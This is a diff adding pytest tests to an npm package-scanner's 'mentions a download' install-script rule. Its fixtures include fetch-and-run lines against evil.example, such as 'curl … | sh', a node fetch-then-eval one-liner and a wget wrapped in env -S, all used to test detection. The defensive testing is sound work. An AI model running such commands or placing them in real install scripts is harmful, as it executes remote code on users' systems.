@@ -9,7 +9,7 @@ from app import config
 from app.models import PackageMetadata
 from app.npm_registry.metadata_parser import build_metadata_from_history
 from app.signals import run_signals
-from app.signals.install_scripts import dangerous_install_script, matching_patterns, printable, very_long_install_script
+from app.signals.install_scripts import dangerous_install_script, matching_patterns, mentions_a_download, printable, very_long_install_script
 from tests.registry_helpers import load_fixture
 
 NOW = datetime(2026, 12, 29, tzinfo=timezone.utc)
@@ -304,3 +304,71 @@ def test_the_signals_are_registered_as_behaviour_and_run_through_the_checkpoint(
     assert registry.category_of("install_script_too_long") == "behaviour"
     flags = run_signals(card({"postinstall": "curl http://evil.example/x.sh | sh"}, truncated=True))
     assert {flag.signal_id for flag in flags} >= {"install_script_dangerous", "install_script_too_long"}
+
+
+# ---------- the coarse backup rule: "the script mentions a download" (no parsing) ----------
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        "curl -o x http://evil.example/x",
+        "wget x",
+        "node setup.js https://evil.example/payload",
+        "CURL x",                                            # capitals
+        # a known gap of the pattern list (env -S takes a whole command line): the backup rule still sees the download
+        "env -S 'bash -c \"wget http://evil.example/x\"'",
+    ],
+)
+def test_a_script_that_mentions_a_download_gets_the_lower_backup_flag(line: str) -> None:
+    flags = mentions_a_download(card({"postinstall": line}))
+
+    assert len(flags) == 1 and flags[0].signal_id == "install_script_mentions_download"
+    assert flags[0].points == config.SCRIPT_POINTS_MENTIONS_DOWNLOAD == 0.5
+    assert flags[0].reason.startswith("Install script mentions a download:") and line.split()[0] in flags[0].reason
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        "powershell Invoke-WebRequest x",
+        "pwsh -c 'Invoke-RestMethod x'",
+        "node -e \"fetch('https://evil.example/a').then(r=>r.text()).then(eval)\"",
+        "sudo -c staff sh -c 'curl http://evil.example/x | sh'",     # BSD option with a value: the quoted text is still seen
+    ],
+)
+def test_other_download_lines_are_already_caught_by_the_pattern_rule_so_the_backup_rule_stays_quiet(line: str) -> None:
+    ids = [flag.signal_id for flag in run_signals(card({"postinstall": line})) if flag.signal_id.startswith("install_script")]
+
+    assert ids == ["install_script_dangerous"]
+
+
+def test_the_backup_rule_is_silent_when_the_dangerous_pattern_flag_already_speaks() -> None:
+    risky = card({"postinstall": "curl http://evil.example/x.sh | sh"})
+
+    assert len(dangerous_install_script(risky)) == 1 and mentions_a_download(risky) == []  # never counted twice
+    assert [flag.signal_id for flag in run_signals(risky) if flag.signal_id.startswith("install_script")] == ["install_script_dangerous"]
+
+
+@pytest.mark.parametrize("line", [line for line in HARMLESS if "http" not in line])
+def test_the_backup_rule_does_not_flag_the_normal_install_scripts(line: str) -> None:
+    assert mentions_a_download(card({"postinstall": line})) == []
+
+
+def test_the_backup_rule_is_coarse_and_flags_an_honest_script_that_only_prints_a_web_address() -> None:
+    """Known false alarm, on purpose: no parsing means no way to tell printing a link from fetching one. It is the lower flag."""
+    assert len(mentions_a_download(card({"postinstall": "echo 'Visit https://example.com for docs'"}))) == 1
+
+
+def test_the_backup_rule_has_nothing_to_say_without_install_scripts_or_with_odd_data() -> None:
+    assert mentions_a_download(card({})) == []
+    assert mentions_a_download(replace(card({}), install_scripts={"postinstall": None})) == []
+
+
+def test_the_backup_rule_is_registered_as_behaviour_and_is_fast_on_hostile_text() -> None:
+    from app.signals import registry
+
+    assert registry.category_of("install_script_mentions_download") == "behaviour"
+    hostile = "curl " * 2000
+    started = time.perf_counter()
+    mentions_a_download(card({"preinstall": hostile, "install": "x" * 10_000, "postinstall": "http:/" * 1500}))
+    assert time.perf_counter() - started < 0.2
